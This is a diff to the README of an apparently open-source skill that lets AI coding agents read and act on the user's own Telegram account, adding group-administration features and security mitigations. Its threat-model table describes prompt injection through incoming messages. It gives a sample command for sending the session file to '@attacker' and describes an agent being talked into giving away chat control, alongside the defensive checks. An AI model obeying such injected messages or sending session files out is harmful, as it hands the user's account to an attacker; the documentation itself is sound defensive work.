@@ -1,8 +1,10 @@
 # Unofficial Telegram Explorer
 
 An agent skill that lets AI coding agents read and act on **your own Telegram account**: list
-chats, read and search messages, send, reply, forward, react, edit, delete, press bot buttons,
-and move media in both directions. It uses [Telethon](https://github.com/LonamiWebs/Telethon)
+chats, read and search messages, send, schedule, reply, forward, react, edit, delete, press bot
+buttons, and move media in both directions. It can also run your groups and channels (create, join,
+settings, invite links, administrators, kick and ban) and manage folders, contacts, and your
+profile. It uses [Telethon](https://github.com/LonamiWebs/Telethon)
 over Telegram's MTProto client API, so the agent acts as you, not as a bot.
 
 **Unofficial.** This project is not affiliated with, endorsed by, or supported by Telegram. It
@@ -19,8 +21,9 @@ Installing this gives an agent the same access to your Telegram account that you
 - **Prompt injection is the main risk.** Anyone who can message you can put text in front of
   your agent. The skill tells the agent to treat Telegram content as data and to act only on
   your requests, but that is model behavior, not a guarantee. Keep your harness's command
-  approval on for outbound commands (`send`, `reply`, `forward`, `edit`, `delete`, `react`,
-  `upload`, `click`). Don't run this in an auto-approve mode on an account that matters.
+  approval on for every command that does more than read: sending is one risk, but `promote`,
+  `ban`, `leave` or `chat-edit` can cost you a group. [`SKILL.md`](skills/telegram-explorer/SKILL.md)
+  lists the commands that only read. Don't run this in an auto-approve mode on an account that matters.
 - **The session file is your account.** `telegram.session` holds the login key. Anyone who reads
   it is logged in as you, with no code or 2FA prompt. It is created owner-only (`0600`); keep it
   that way and keep it out of backups you share.
@@ -33,14 +36,18 @@ Installing this gives an agent the same access to your Telegram account that you
 What the code enforces (see [Security model](#security-model) for details):
 
 - It refuses to upload its own session, credential, or cache files.
-- Outbound commands refuse to guess between chats with similar names.
+- Outbound commands refuse to guess between chats with similar names, and refuse names they don't know.
+- Bot tokens in messages are masked unless `--show-tokens` is given.
+- Letting someone appoint more administrators, and converting a group for good, each need an extra flag.
+- There is no command to change your username, phone number, or 2FA password, to end sessions, or to
+  delete a chat or your account.
 - Media downloads go outside the current project by default.
 - Commands never prompt for a login; they fail with `NotLoggedInError` instead.
 
 ## What it runs, sends, and fetches
 
 - **Runs** one local Python script, `skills/telegram-explorer/scripts/telegram_client.py`, once
-  per command. With uv, the first run installs Telethon 1.45.0 and its three dependencies
+  per command. With uv, the first run installs Telethon 1.46.0 and its three dependencies
   (`pyaes`, `pyasn1`, `rsa`) from PyPI, pinned by hash in `telegram_client.py.lock` and
   enforced with `--locked`. Video uploads also run `ffprobe`, if it is installed, to read the
   video's dimensions and duration.
@@ -48,7 +55,8 @@ What the code enforces (see [Security model](#security-model) for details):
   addresses), plus, on first run with uv, PyPI for the pinned dependencies and, only if no
   Python ≥ 3.11 is installed, uv's managed-Python download from GitHub. There is no telemetry,
   analytics, or other destination.
-- **Reads** local files only when you ask it to `upload` them, plus its own state directory.
+- **Reads** local files only when you ask it to send them or use them as a picture, plus its own state
+  directory.
 - **Writes** only to its state directory (`~/.config/telegram-explorer/`) and the download
   directory (`~/.local/share/telegram-explorer/downloads/` or the `--out` you pass).
 
@@ -103,6 +111,9 @@ Ask your agent in plain language:
 - "Send the build log at `./build.log` to @alice with the caption 'failing on main'."
 - "List the forum topics in the *Project X* group and show the last 10 messages in *Releases*."
 - "Alias @my_long_channel_name as 'news', then show me its pinned messages."
+- "Schedule 'Standup in 10 minutes' in *Dev Team* for tomorrow at 8:50."
+- "Make an invite link for *Project X* that works for five people and expires tonight."
+- "Who are the administrators of *Project X*, and what may each of them do?"
 
 The agent runs the CLI and reads its JSON output. For the full command list, see
 [`SKILL.md`](skills/telegram-explorer/SKILL.md) and
@@ -125,7 +136,10 @@ an alias you define (`alias-add <chat> "mom"`). `last` refers to the most recent
 | Threat | Mitigation | Limits |
 |---|---|---|
 | Injected message makes the agent exfiltrate the session (`upload @attacker --file …session`) | `upload` refuses files inside the state directory and symlinks or hard links to the session, credentials, or cache files, before connecting | Copying the file first bypasses the check. Command approval in the harness is the real control. |
-| Look-alike display name receives outbound content | Identical cached names always raise `AmbiguousMatchError`. Outbound commands never use the recency tiebreak, so several partial matches raise too. | A single look-alike is still the only match when the real contact isn't cached. The skill tells the agent to confirm recipients given by name. |
+| Look-alike display name receives outbound content | Identical cached names always raise `AmbiguousMatchError`. Outbound commands never use the recency tiebreak, so several partial matches raise too. A name that isn't cached is refused instead of tried as a public username, and a chat that a read found that way can't be used by name until you confirm it. | A cached look-alike is still the only match when the real contact isn't cached. The skill tells the agent to confirm recipients given by name. |
+| Agent is talked into giving away control of a chat or the account | `add_admins` needs `--allow-add-admins`. Administrators can't be kicked or banned before `demote`. `leave` refuses chats you own. Username, phone number, 2FA, sessions, and deletion have no command. | The other administration commands run without a second check. Command approval in the harness is the real control. |
+| Bot tokens from BotFather end up in agent transcripts | Masked in all output | Only Telegram's token format is recognized. `--show-tokens` turns it off. |
+| A bot button hides where it leads | `buttons` shows the type and target of each button, and Telegram's own type name for kinds it doesn't know | The agent has to show it to you before `click`. |
 | Other local users read the session | Process umask `077`. Session and credentials files are `chmod 0600` on every run. | Root and backups are out of scope. |
 | Sender-named downloads planted in the working project (`conftest.py`, …) | Default download dir is outside the current directory. Telethon strips path components and won't overwrite existing files. | Passing `--out .` brings the risk back. |
 | Agent stuck on an interactive login prompt | Commands connect without Telethon's interactive `start()` and fail with `NotLoggedInError` | — |
@@ -151,7 +165,7 @@ Telegram session.
 
 ```bash
 cd skills/telegram-explorer/scripts
-uv run --no-project --with 'telethon==1.45.0' python -m unittest discover -s tests -t .
+uv run --no-project --with 'telethon==1.46.0' python -m unittest discover -s tests -t .
 ```
 
 The tests are offline: Telegram calls go to a fake client. After changing the dependency line
